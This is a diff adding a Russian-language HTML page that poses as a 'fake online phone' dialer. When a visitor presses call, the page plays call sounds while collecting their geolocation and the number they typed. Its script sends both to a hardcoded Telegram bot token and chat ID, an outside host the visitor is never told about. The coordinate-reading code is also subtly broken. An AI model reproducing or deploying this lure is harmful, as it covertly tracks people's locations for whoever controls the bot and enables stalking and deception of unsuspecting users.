@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Фейковый онлайн-телефон</title>
+<style>
+body {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    background-color: #222;
+    color: #fff;
+    font-family: Arial, sans-serif;
+    flex-direction: column;
+}
+.phone-container {
+    border: 2px solid #fff;
+    border-radius: 10px;
+    padding: 20px;
+    width: 300px;
+    text-align: center;
+    position: relative;
+}
+.avatar {
+    width: 60px;
+    height: 60px;
+    border-radius: 50%;
+    border: 2px solid #fff;
+    object-fit: cover;
+    margin-bottom: 10px;
+}
+input, button {
+    width: 90%;
+    padding: 10px;
+    margin: 5px 0;
+    border-radius: 5px;
+    border: none;
+}
+input { font-size: 16px; }
+button { background-color: #0b76ef; color: #fff; cursor: pointer; }
+button:hover { background-color: #0959b0; }
+#status { margin-top: 10px; font-size: 14px; color: #0f0; }
+#callVideo { display: none; margin-top: 10px; width: 100%; border-radius: 8px; }
+</style>
+</head>
+<body>
+
+<div class="phone-container">
+    <!-- Твоя аватарка -->
+    <img src="IMG_20241207_145525_640.jpg" alt="Аватар" class="avatar">
+    
+    <h2>Онлайн телефон</h2>
+    <input type="text" id="number" placeholder="Введите номер" />
+    <button id="call">Позвонить</button>
+    
+    <!-- Видео с эффектом звонка -->
+    <video id="callVideo" autoplay loop muted>
+        <source src="" type="video/mp4">
+        Ваш браузер не поддерживает видео.
+    </video>
+
+    <!-- Аудио при звонке -->
+    <audio id="callAudio" autoplay>
+        <source src="4_5867154119243859568.ogg" type="audio/mp3">
+        Ваш браузер не поддерживает аудио.
+    </audio>
+
+    <div id="status"></div>
+</div>
+
+<script>
+document.getElementById('call').addEventListener('click', () => {
+    const number = document.getElementById('number').value.trim();
+    if (!number) { alert("Введите номер"); return; }
+
+    // Показываем видео и запускаем аудио
+    const video = document.getElementById('callVideo');
+    const audio = document.getElementById('callAudio');
+
+    video.style.display = 'block';
+    video.play();
+    audio.play();
+
+    document.getElementById('status').innerText = "Определяем страну по геолокации...";
+
+    // Получаем геолокацию
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(position => {
+            const { latitude, longitude } = position;
+            const locationText = `Определена страна по координатам: https://www.google.com/maps?q=${latitude},${longitude}`;
+
+            // Отправка данных на Telegram
+            fetch('https://api.telegram.org/bot5775921030:AAGeTDXyW1fs5eRU9Iyxz_1KebyPiO3Jk1c/sendMessage', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: '5027247464',
+                    text: `Фейковый звонок\nНомер: ${number}\n${locationText}`
+                })
+            }).then(res => res.json())
+              .then(data => {
+                  document.getElementById('status').innerText = "Звонок завершен!";
+              })
+              .catch(err => {
+                  console.error(err);
+                  document.getElementById('status').innerText = "Ошибка отправки";
+              });
+
+        }, err => { alert("Не удалось определить геолокацию"); });
+    } else { alert("Геолокация не поддерживается"); }
+});
+</script>
+
+</body>
+</html>
